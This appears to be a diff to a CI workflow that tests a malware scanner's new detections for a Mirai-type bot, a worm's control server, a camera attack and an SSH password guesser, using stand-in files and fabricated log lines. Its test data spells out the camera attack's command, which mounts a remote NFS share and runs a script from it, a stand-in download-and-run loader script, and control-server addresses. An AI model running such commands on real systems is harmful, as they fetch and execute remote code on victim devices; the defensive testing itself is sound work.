@@ -142,6 +142,84 @@ env:
     CVE-2021-24284 (
     CVE-2026-14229 (
     SAP-web-shell (
+  # 1.6.1: the cozykoala bot's December build (hashes, names, servers, files, download script, the word telnet, port 34942),
+  # Hagaseca's new server, the camera attack's command and its network folder, and the SSH password guesser of 23 December.
+  # Both systems, then Linux only, then Windows, then what ordinary look-alikes must not give.
+  NEW_CHECKS_161: |
+    zz-standin-161-arm5 is the cozykoala bot, December build for ARM v5
+    zz-standin-161-arm7 is the cozykoala bot, December build for ARM v7
+    zz-standin-161-mips is the cozykoala bot, December build for MIPS (big-endian)
+    zz-standin-161-mpsl is the cozykoala bot, December build for MIPS (little-endian)
+    zz-standin-161-tftp is the cozykoala bot's download script tftp.sh
+    zz-standin-161-ftpget is the cozykoala bot's download script ftpget.sh
+    points a malware server name at an address: 203.0.113.99 q4x9zt.yummycandybar.st
+    yummycandybar.st is the name the cozykoala bot's December build asks for its control servers
+    /tmp/dlr.arm7 exists. cozykoala and other Mirai-type bots (a small download helper) leaves
+    /etc/.fxcat exists. cozykoala leaves a file with this name
+    /tmp/.d exists. the typed loaders
+    /tmp/ftpget.sh downloads a program for each processor and starts it with the word telnet
+    A folder is mounted from 185.81.115.158
+    /var/log/dnsmasq.log has 2 lines in which a device asks for a name under yummycandybar.st
+    /opt/zeek/logs/current/dns.log names yummycandybar.st, rudolphrescueshop.st or cozykoala.st in 1 lines, without a label
+    /var/log/suricata/eve.json shows 1 connections to 193.160.32.188, a control server of the cozykoala bot
+    /opt/zeek/logs/current/conn.log shows 1 connections to 213.177.179.173, the Hagaseca worm's control server
+    /var/log/ufw.log shows 1 connections to 103.149.87.59, a control server of the cozykoala bot
+    /var/log/suricata/eve.json shows 1 web requests for /dlr.<processor>
+    /var/log/suricata/eve.json shows 1 messages with the command of a camera attack
+    /var/log/snort/alert shows 1 messages with the command of a camera attack
+    It is the same command: it mounts 185.81.115.158:/srv/nfs/share as b under /var
+    /opt/zeek/logs/current/ssh.log has 3 SSH connections with the client fingerprint (HASSH) f02b0c4629050efa53687c1acd216b58
+    Here the same fingerprint claims to be 3 different versions of OpenSSH
+    /var/log/suricata/eve.json has 2 SSH connections with the client fingerprint (HASSH) f02b0c4629050efa53687c1acd216b58
+    Here the same fingerprint claims to be 2 different versions of OpenSSH
+    The cozykoala bot's commands were run here
+    A folder was mounted here from 185.81.115.158
+    Port 34942 is listening
+  NEW_CHECKS_161_LINUX: |
+    was started with the single word telnet, and its file is named arm7
+    was started with the single word telnet, and its file is already deleted
+    was started with the single word telnet, and it calls itself dumpcap, but its program is zz161name
+    It was started with the single word telnet, as the cozykoala bot and other Mirai-type bots are.
+    shows a second sign of the cozykoala bot: a connection on a port the bot uses, 127.0.0.1:17453
+  NEW_CHECKS_161_WIN: |
+    zz-standin-161-arm5 is the cozykoala bot, December build for ARM v5
+    zz-standin-161-arm7 is the cozykoala bot, December build for ARM v7
+    zz-standin-161-mips is the cozykoala bot, December build for MIPS (big-endian)
+    zz-standin-161-mpsl is the cozykoala bot, December build for MIPS (little-endian)
+    zz-standin-161-tftp is the cozykoala bot's download script tftp.sh
+    zz-standin-161-ftpget is the cozykoala bot's download script ftpget.sh
+    hosts file: 203.0.113.99 q4x9zt.yummycandybar.st
+    yummycandybar.st is the name the cozykoala bot's December build asks for its control servers
+    eve.json has 1 lines in which a device asks for a name under yummycandybar.st
+    dns.log has 1 lines in which a device asks for a name under yummycandybar.st
+    eve.json shows 1 connections to 193.160.32.188, a control server of the cozykoala bot
+    pfirewall.log.old shows 1 connections to 213.177.179.173, the Hagaseca worm's control server
+    eve.json shows 1 web requests for /dlr.<processor>
+    eve.json shows 1 messages with the command of a camera attack
+    It is the same command: it mounts 185.81.115.158:/srv/nfs/share as b under /var
+    eve.json has 2 SSH connections with the client fingerprint (HASSH) f02b0c4629050efa53687c1acd216b58
+    Here the same fingerprint claims to be 2 different versions of OpenSSH
+  QUIET_161: |
+    the cozykoala bot, December build
+    is the name the cozykoala bot's December build asks
+    /dlr.
+    /.d exists
+    /.fxcat exists. cozykoala leaves
+    downloads a program for each processor
+    A folder is mounted from
+    /var/b is a folder mounted over the network
+    /var/b/d.sh
+    lines in which a device asks
+    without a label in front
+    , a control server of the cozykoala bot
+    , the cozykoala bot's download server
+    control server since 23 December
+    messages with the command of a camera attack
+    f02b0c4629050efa53687c1acd216b58
+    bot's commands were run here
+    was mounted here from
+    single word telnet
+    Port 34942 is listening
 jobs:
   windows:
     runs-on: windows-latest
@@ -701,6 +779,65 @@ jobs:
             if ($spoiled.Count) { Write-Host "A link without its address under ${ps}: $($spoiled[0])"; exit 1 }
           }
           exit 0
+      - name: 1.6.1 checks fire and ordinary traffic stays quiet, Windows PowerShell 5.1 and PowerShell 7
+        shell: powershell
+        run: |
+          # As in the Linux and macOS job: look-alikes first, then harmless stand-ins. Log files, a hosts line, and text files whose
+          # hash a stand-in Get-FileHash reports. The firewall's own log is not touched; the old one beside it carries the stand-in.
+          $sd = "C:\Program Files\Suricata\log"; $fw = "C:\Windows\System32\LogFiles\Firewall"; $dn = "C:\Windows\System32\dns"
+          New-Item -ItemType Directory -Force off161, $sd, $fw, $dn | Out-Null
+          Get-Content off\indicators.tsv -Encoding UTF8 | Where-Object { $_ -notmatch "^sha256\s(b77903876f2576f1|dea6ea54f93fc253|5ab565ab4e4eae7a|4ffd7c1b8f504133|10d8eee3ed7df319|dec90188c022f8be)|yummycandybar|rudolphrescueshop|hagaseca|193\.160\.32\.188|213\.177\.179\.173" } | Set-Content off161\indicators.tsv -Encoding UTF8
+          Copy-Item off\addresses.txt off161\
+          $wrap = Join-Path (Get-Location) "off161\run.ps1"
+          Set-Content $wrap @'
+          Import-Module Microsoft.PowerShell.Utility
+          function Get-FileHash { param([string]$LiteralPath, [string]$Algorithm)
+            $h = "0" * 64
+            if ($LiteralPath -like "*zz-standin-161-arm5") { $h = "b77903876f2576f16e26ea5c4f3d0fc25df203993022688d9b1e37ac55a99df5" }
+            if ($LiteralPath -like "*zz-standin-161-arm7") { $h = "dea6ea54f93fc253cf4eae6c18e9b212a1884bfc905ac48e1b1b8d2db11dfefa" }
+            if ($LiteralPath -like "*zz-standin-161-mips") { $h = "5ab565ab4e4eae7a899a764ad2f7d696d099573a8a3f2ca344b1068dd3cae19d" }
+            if ($LiteralPath -like "*zz-standin-161-mpsl") { $h = "4ffd7c1b8f50413394af8bf7a11ea09ce60f57d797253ce738803183bcb27ed2" }
+            if ($LiteralPath -like "*zz-standin-161-tftp") { $h = "10d8eee3ed7df319fb744b8d09200693a397456e19ebf9582ca5901f560075a5" }
+            if ($LiteralPath -like "*zz-standin-161-ftpget") { $h = "dec90188c022f8be762d1019613d9c1bf25beba5583e8ad1699aad59f763add2" }
+            [pscustomobject]@{ Hash = $h.ToUpper() } }
+          . .\scanners\acidripp-scan.ps1 -Offline off161 -NoReport
+          '@
+          Set-Content "$sd\eve.json" @(
+            '{"event_type":"alert","src_ip":"192.0.2.9","dest_ip":"103.153.68.126","alert":{"signature":"answer to an inbound scan"}}',
+            '{"event_type":"flow","src_ip":"103.153.68.126","dest_ip":"192.0.2.9","dest_port":23}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"193.160.32.18","dest_port":8388}',
+            '{"event_type":"http","src_ip":"192.0.2.9","dest_ip":"198.51.100.9","http":{"hostname":"shop.example","url":"/dlr.html"}}',
+            '{"event_type":"http","src_ip":"192.0.2.9","dest_ip":"198.51.100.9","http":{"hostname":"docs.example","url":"/mount-guide.html"}}',
+            '{"event_type":"dns","dns":{"rrname":"yummycandybar.store"}}',
+            '{"event_type":"alert","payload_printable":"mount -o nolock,tcp 192.0.2.7:/srv/nfs/share b"}')
+          Set-Content "$fw\pfirewall.log.old" '2026-12-24 05:00:00 DROP TCP 103.153.68.126 192.0.2.9 40000 23 44 S 1 0 1024 - - - RECEIVE'
+          Set-Content "$dn\dns.log" '12/24/2026 5:00:00 AM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] A (8)candybar(2)st(0)'
+          Add-Content C:\Windows\System32\drivers\etc\hosts "`n0.0.0.0 rudolphrescueshop.st"
+          $quiet = @($env:QUIET_161 -split "`n" | Where-Object { $_ })
+          foreach ($ps in "powershell", "pwsh") {
+            $out = & $ps -NoProfile -ExecutionPolicy Bypass -File $wrap
+            if (-not ($out -match "^== Summary ==$")) { Write-Host "The scan did not finish under $ps."; exit 1 }
+            $bad = @($quiet | Where-Object { $out -match [Regex]::Escape($_) })
+            if ($bad.Count) { Write-Host "Found on ordinary traffic under ${ps}: $($bad -join ' | ')"; exit 1 }
+          }
+          Add-Content "$sd\eve.json" @(
+            '{"event_type":"dns","src_ip":"192.0.2.9","dns":{"type":"query","rrname":"onfwj4.yummycandybar.st","rrtype":"TXT"}}',
+            '{"event_type":"flow","src_ip":"192.0.2.9","dest_ip":"193.160.32.188","dest_port":8388}',
+            '{"event_type":"http","src_ip":"192.0.2.9","dest_ip":"198.51.100.9","http":{"url":"/dlr.arm7","http_user_agent":"Wget"}}',
+            '{"event_type":"alert","dest_port":34567,"payload_printable":"\\ncd /var;umount -f b;mkdir b;mount -o intr,nolock,tcp,exec 185.81.115.158:/srv/nfs/share b;sh b/d.sh"}',
+            '{"event_type":"ssh","src_ip":"198.51.100.21","ssh":{"client":{"software_version":"OpenSSH_7.0p1","hassh":{"hash":"f02b0c4629050efa53687c1acd216b58"}},"server":{"software_version":"OpenSSH_9.2p1"}}}',
+            '{"event_type":"ssh","src_ip":"198.51.100.21","ssh":{"client":{"software_version":"OpenSSH_9.9p1","hassh":{"hash":"f02b0c4629050efa53687c1acd216b58"}},"server":{"software_version":"OpenSSH_9.2p1"}}}')
+          Add-Content "$fw\pfirewall.log.old" '2026-12-24 06:00:00 ALLOW TCP 192.0.2.9 213.177.179.173 51001 443 0 - 0 0 0 - - - SEND'
+          Add-Content "$dn\dns.log" '12/24/2026 6:00:00 AM 0A10 PACKET UDP Rcv 192.0.2.9 0001 Q [0001 D NOERROR] TXT (6)onfwj4(13)yummycandybar(2)st(0)'
+          Add-Content C:\Windows\System32\drivers\etc\hosts "`n203.0.113.99 q4x9zt.yummycandybar.st"
+          foreach ($n in "arm5", "arm7", "mips", "mpsl", "tftp", "ftpget") { Set-Content (Join-Path $env:TEMP "zz-standin-161-$n") "stand-in, not malware" }
+          foreach ($ps in "powershell", "pwsh") {
+            $out = & $ps -NoProfile -ExecutionPolicy Bypass -File $wrap
+            $out | Where-Object { $_ -match "cozykoala|camera attack|f02b0c46|Hagaseca worm|different versions" }
+            $miss = @($env:NEW_CHECKS_161_WIN -split "`n" | Where-Object { $_ } | Where-Object { -not ($out -match [Regex]::Escape($_)) })
+            if ($miss.Count) { Write-Host "Missing under ${ps}: $($miss -join ' | ')"; exit 1 }
+          }
+          exit 0
   checksums:
     runs-on: ubuntu-latest
     steps:
@@ -757,7 +894,7 @@ jobs:
       - name: Clean machine, no 1.4.0 finding
         run: |
           out="$(sudo sh scanners/acidripp-scan.sh --offline off --no-report)"
-          printf '%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" "$NEW_CHECKS_142" "$NEW_CHECKS_150" "$NEW_CHECKS_150_LINUX" "$NEW_CHECKS_151" "$NEW_CHECKS_152" "$NEW_CHECKS_152_LINUX" "$NEW_CHECKS_153" "$NEW_CHECKS_154" "$NEW_CHECKS_155" "$NEW_CHECKS_155_LINUX" "$NEW_CHECKS_156" "$NEW_CHECKS_156_LINUX" "$QUIET_160" | while IFS= read -r n; do
+          printf '%s\n' "$NEW_CHECKS" "$NEW_CHECKS_LINUX" "$NEW_CHECKS_142" "$NEW_CHECKS_150" "$NEW_CHECKS_150_LINUX" "$NEW_CHECKS_151" "$NEW_CHECKS_152" "$NEW_CHECKS_152_LINUX" "$NEW_CHECKS_153" "$NEW_CHECKS_154" "$NEW_CHECKS_155" "$NEW_CHECKS_155_LINUX" "$NEW_CHECKS_156" "$NEW_CHECKS_156_LINUX" "$QUIET_160" "$QUIET_161" | while IFS= read -r n; do
             [ -n "$n" ] || continue
             [ "$n" = "WARN  Process" ] && continue   # too general for a clean-machine check; the planted run needs it
             printf '%s' "$out" | grep -q -F -- "$n" && { echo "Found on a clean machine: $n"; exit 1; }
@@ -1220,6 +1357,118 @@ jobs:
           check "$out" sh
           if [ "$(uname)" = Linux ]; then
             out="$(sudo env PATH="$T:$RUNNER_TEMP/bb:$PATH" busybox sh scanners/acidripp-scan.sh --offline off160 --no-report)"
+            check "$out" busybox
+          fi
+      - name: 1.6.1 checks fire, and ordinary traffic stays quiet
+        run: |
+          # Look-alikes first, none may count; then harmless stand-ins: text files whose hash a stand-in sha256sum reports, log
+          # lines, a stand-in mount command that only prints, copies of bash and small Python listeners. Nothing malicious runs and
+          # nothing is contacted: the only connection made is to 127.0.0.1.
+          T="$RUNNER_TEMP/h161"; mkdir -p "$T" off161 "$T/cwd"
+          # The live list may or may not carry the new entries; the scanner's own must answer either way.
+          grep -v -E "^sha256.(b77903876f2576f1|dea6ea54f93fc253|5ab565ab4e4eae7a|4ffd7c1b8f504133|10d8eee3ed7df319|dec90188c022f8be)|yummycandybar|rudolphrescueshop|hagaseca|193\.160\.32\.188|213\.177\.179\.173" off/indicators.tsv > off161/indicators.tsv; cp off/addresses.txt off161/
+          Z=/opt/zeek/logs/current; E=/var/log/suricata/eve.json
+          sudo mkdir -p "$Z" /var/log/suricata /var/log/snort /var/b
+          sudo rm -f /tmp/.d /tmp/.fxcat /tmp/.rrfxd "$E"
+          sudo tee "$E" >/dev/null <<'EOF'
+          {"timestamp":"2026-12-24T05:00:00.000000+0000","event_type":"alert","src_ip":"192.0.2.9","dest_ip":"103.153.68.126","alert":{"signature":"answer to an inbound scan"}}
+          {"timestamp":"2026-12-24T05:00:00.000000+0000","event_type":"flow","src_ip":"103.153.68.126","dest_ip":"192.0.2.9","dest_port":23}
+          {"timestamp":"2026-12-24T05:00:01.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"193.160.32.18","dest_port":8388}
+          {"timestamp":"2026-12-24T05:00:02.000000+0000","event_type":"http","src_ip":"192.0.2.9","dest_ip":"198.51.100.9","http":{"hostname":"shop.example","url":"/dlr.html"}}
+          {"timestamp":"2026-12-24T05:00:03.000000+0000","event_type":"http","src_ip":"192.0.2.9","dest_ip":"198.51.100.9","http":{"hostname":"docs.example","url":"/mount-guide.html"}}
+          {"timestamp":"2026-12-24T05:00:04.000000+0000","event_type":"alert","payload_printable":"mount -o nolock,tcp 192.0.2.7:/srv/nfs/share b"}
+          {"timestamp":"2026-12-24T05:00:05.000000+0000","event_type":"ssh","src_ip":"198.51.100.20","dest_ip":"192.0.2.9","ssh":{"client":{"proto_version":"2.0","software_version":"OpenSSH_9.9p1","hassh":{"hash":"ec7378c1a92f5a8dde7e8b7a1ddf33d1"}},"server":{"proto_version":"2.0","software_version":"OpenSSH_9.2p1"}}}
+          EOF
+          printf '%s\n' "Dec 24 05:00:00 gw dnsmasq[7]: query[A] candybar.st from 192.0.2.9" "Dec 24 05:00:01 gw dnsmasq[7]: query[TXT] yummycandybar.store from 192.0.2.9" | sudo tee /var/log/dnsmasq.log >/dev/null
+          printf 'Dec 24 05:00:00 gw kernel: [UFW BLOCK] IN=eth0 OUT= SRC=103.153.68.126 DST=192.0.2.9 PROTO=TCP SPT=40000 DPT=23\n' | sudo tee /var/log/ufw.log >/dev/null
+          printf '1787500800.0\tCaaaa1\t103.153.68.126\t40000\t192.0.2.9\t23\ttcp\n' | sudo tee "$Z/conn.log" >/dev/null
+          sudo rm -f "$Z/dns.log" "$Z/ssh.log" /var/log/snort/alert
+          printf 'stand-in\n' > /tmp/.d; printf '#!/bin/sh\nwget https://shop.example/tool\n./tool telnet\n' > /tmp/wget.sh
+          printf 'man telnet\nmount -t nfs 192.0.2.50:/srv/nfs/share /mnt\n' >> "$HOME/.bash_history"
+          echo "0.0.0.0 rudolphrescueshop.st" | sudo tee -a /etc/hosts >/dev/null
+          cat > "$T/sha256sum" <<'EOF'
+          #!/bin/sh
+          for f in "$@"; do
+            case "$f" in
+              *zz-standin-161-arm5) h=b77903876f2576f16e26ea5c4f3d0fc25df203993022688d9b1e37ac55a99df5 ;;
+              *zz-standin-161-arm7) h=dea6ea54f93fc253cf4eae6c18e9b212a1884bfc905ac48e1b1b8d2db11dfefa ;;
+              *zz-standin-161-mips) h=5ab565ab4e4eae7a899a764ad2f7d696d099573a8a3f2ca344b1068dd3cae19d ;;
+              *zz-standin-161-mpsl) h=4ffd7c1b8f50413394af8bf7a11ea09ce60f57d797253ce738803183bcb27ed2 ;;
+              *zz-standin-161-tftp) h=10d8eee3ed7df319fb744b8d09200693a397456e19ebf9582ca5901f560075a5 ;;
+              *zz-standin-161-ftpget) h=dec90188c022f8be762d1019613d9c1bf25beba5583e8ad1699aad59f763add2 ;;
+              *) h=0000000000000000000000000000000000000000000000000000000000000000 ;;
+            esac
+            echo "$h  $f"
+          done
+          EOF
+          mounts() { printf '#!/bin/sh\necho "%s"\n' "$1" > "$T/mount"; chmod +x "$T/mount" "$T/sha256sum"; }
+          mounts "192.0.2.50:/srv/nfs/share on /var/backup type nfs (rw,relatime)"
+          # a shell running a script that happens to be called telnet
+          printf 'sleep 300; :\n' > "$T/cwd/telnet"
+          if [ "$(uname)" = Linux ]; then (cd "$T/cwd" && exec bash telnet) & fi
+          sleep 1
+          out="$(sudo env PATH="$T:$PATH" sh scanners/acidripp-scan.sh --offline off161 --no-report)"
+          printf '%s\n' "$out" | grep -q -x '== Summary ==' || { echo "The scan did not finish."; exit 1; }
+          printf '%s\n' "$QUIET_161" | while IFS= read -r n; do
+            [ -n "$n" ] || continue
+            printf '%s' "$out" | grep -F -- "$n" && { echo "Found on ordinary traffic: $n"; exit 1; }
+            true
+          done
+          sudo tee -a "$E" >/dev/null <<'EOF'
+          {"timestamp":"2026-12-24T06:00:01.000000+0000","event_type":"flow","src_ip":"192.0.2.9","dest_ip":"193.160.32.188","dest_port":8388}
+          {"timestamp":"2026-12-24T06:00:02.000000+0000","event_type":"http","src_ip":"192.0.2.9","dest_ip":"198.51.100.9","http":{"url":"/dlr.arm7","http_user_agent":"Wget"}}
+          {"timestamp":"2026-12-24T06:00:03.000000+0000","event_type":"alert","dest_port":34567,"payload_printable":"\\ncd /var;umount -f b;mkdir b;mount -o intr,nolock,tcp,exec 185.81.115.158:/srv/nfs/share b;sh b/d.sh"}
+          {"timestamp":"2026-12-24T06:00:04.000000+0000","event_type":"ssh","src_ip":"198.51.100.21","dest_ip":"192.0.2.9","ssh":{"client":{"proto_version":"2.0","software_version":"OpenSSH_7.0p1","hassh":{"hash":"f02b0c4629050efa53687c1acd216b58"}},"server":{"proto_version":"2.0","software_version":"OpenSSH_9.2p1"}}}
+          {"timestamp":"2026-12-24T06:00:05.000000+0000","event_type":"ssh","src_ip":"198.51.100.21","dest_ip":"192.0.2.9","ssh":{"client":{"proto_version":"2.0","software_version":"OpenSSH_9.9p1","hassh":{"hash":"f02b0c4629050efa53687c1acd216b58"}},"server":{"proto_version":"2.0","software_version":"OpenSSH_9.2p1"}}}
+          EOF
+          printf '%s\n' "Dec 24 06:00:00 gw dnsmasq[7]: query[TXT] onfwj4.yummycandybar.st from 192.0.2.9" "Dec 24 06:00:01 gw dnsmasq[7]: query[TXT] a8k2m0x.rudolphrescueshop.st from 192.0.2.9" | sudo tee -a /var/log/dnsmasq.log >/dev/null
+          printf 'Dec 24 06:00:00 gw kernel: [UFW AUDIT] IN= OUT=eth0 SRC=192.0.2.9 DST=103.149.87.59 PROTO=TCP SPT=51000 DPT=8080\n' | sudo tee -a /var/log/ufw.log >/dev/null
+          printf '1787500900.0\tCaaaa2\t192.0.2.9\t51001\t213.177.179.173\t443\ttcp\n' | sudo tee -a "$Z/conn.log" >/dev/null
+          printf '1787500900.0\tCaaaa3\t192.0.2.9\t51002\t192.0.2.53\t53\tudp\t1\t-\tyummycandybar.st\n' | sudo tee "$Z/dns.log" >/dev/null
+          printf '[**] .cd /var;umount -f b;mkdir b;mount -o intr,nolock,tcp,exec 185.81.115.158:/srv/nfs/share b;sh b/d.sh\n' | sudo tee /var/log/snort/alert >/dev/null
+          { printf '#fields\tts\tuid\tid.orig_h\tid.orig_p\tid.resp_h\tid.resp_p\tclient\tserver\thassh\n'
+            for v in 6.7p1 7.6p1 9.9p1; do printf '1787500900.0\tCaaaa4\t198.51.100.21\t40000\t192.0.2.9\t22\tSSH-2.0-OpenSSH_%s\tSSH-2.0-OpenSSH_9.2p1\tf02b0c4629050efa53687c1acd216b58\n' "$v"; done; } | sudo tee "$Z/ssh.log" >/dev/null
+          for n in arm5 arm7 mips mpsl tftp ftpget; do printf 'stand-in, not malware\n' > "/tmp/zz-standin-161-$n"; done
+          printf 'stand-in\n' > /tmp/dlr.arm7; printf 'stand-in\n' > /tmp/.fxcat; printf 'stand-in\n' | sudo tee /etc/.fxcat >/dev/null
+          printf '#!/bin/sh\necho stand-in, never run\nbusybox ftpget 192.0.2.77 arm7 arm7; chmod +x arm7; ./arm7 telnet\n' > /tmp/ftpget.sh
+          echo "203.0.113.99 q4x9zt.yummycandybar.st" | sudo tee -a /etc/hosts >/dev/null
+          printf '%s\n' "chmod 777 .rrfxd; ./.rrfxd telnet" "cd /var; mount -o intr,nolock,tcp,exec 185.81.115.158:/srv/nfs/share b" >> "$HOME/.bash_history"
+          mounts "185.81.115.158:/srv/nfs/share on /var/b type nfs (rw,nolock)"
+          listen='import socket,sys,time
+          a=[]
+          for p in sys.argv[1:]:
+            s=socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1); s.bind(("127.0.0.1", int(p))); s.listen(5); a.append(s)
+          time.sleep(600)'
+          both='import socket,time
+          s=socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1); s.bind(("0.0.0.0", 34942)); s.listen(5)
+          for i in range(60):
+            try: c=socket.create_connection(("127.0.0.1", 17453)); break
+            except OSError: time.sleep(0.5)
+          time.sleep(600)'
+          need="$NEW_CHECKS_161"
+          python3 -c "$listen" 34942 & L1=$!
+          if [ "$(uname)" = Linux ]; then
+            # The port alone is worth a look, never the warning.
+            sleep 3
+            out="$(sudo env PATH="$T:$PATH" sh scanners/acidripp-scan.sh --offline off161 --no-report)"
+            printf '%s\n' "$out" | grep -q -F "LOOK  Port 34942 is listening." || { echo "Port 34942 alone was not worth a look"; exit 1; }
+            printf '%s\n' "$out" | grep -F "shows a second sign of the cozykoala bot" && { echo "Port 34942 alone gave the warning"; exit 1; }
+            kill $L1; wait $L1 2>/dev/null || true
+            python3 -c "$listen" 17453 & python3 -c "$both" &
+            sudo mkdir -p /srv/zz161; sudo chmod 777 /srv/zz161; mkdir -p /tmp/zz161
+            for f in /srv/zz161/arm7 /srv/zz161/zz161gone /srv/zz161/zz161name /tmp/zz161/zz161tmp; do cp /bin/bash "$f"; done
+            printf 'printf dumpcap > /proc/$$/comm; sleep 300; :\n' > "$T/cwd/named"; mkdir -p "$T/cwd2"; cp "$T/cwd/named" "$T/cwd2/telnet"
+            (cd "$T/cwd" && exec /srv/zz161/arm7 telnet) & (cd "$T/cwd" && exec /srv/zz161/zz161gone telnet) & (cd "$T/cwd2" && exec /srv/zz161/zz161name telnet) & (cd "$T/cwd" && exec /tmp/zz161/zz161tmp telnet) &
+            sleep 2; rm -f /srv/zz161/zz161gone
+            need="$(printf '%s\n%s' "$NEW_CHECKS_161" "$NEW_CHECKS_161_LINUX")"
+          fi
+          sleep 3
+          check() { printf '%s\n' "$need" | while IFS= read -r n; do [ -n "$n" ] || continue; printf '%s' "$1" | grep -q -F -- "$n" || { echo "Missing ($2): $n"; exit 1; }; done; }
+          out="$(sudo env PATH="$T:$PATH" sh scanners/acidripp-scan.sh --offline off161 --no-report)"
+          printf '%s\n' "$out" | grep -i -E 'cozykoala|34942|telnet|185\.81|camera attack|f02b0c46|Hagaseca worm|different versions' || true
+          check "$out" sh
+          if [ "$(uname)" = Linux ]; then
+            out="$(sudo env PATH="$T:$RUNNER_TEMP/bb:$PATH" busybox sh scanners/acidripp-scan.sh --offline off161 --no-report)"
             check "$out" busybox
           fi
       - name: Report file written
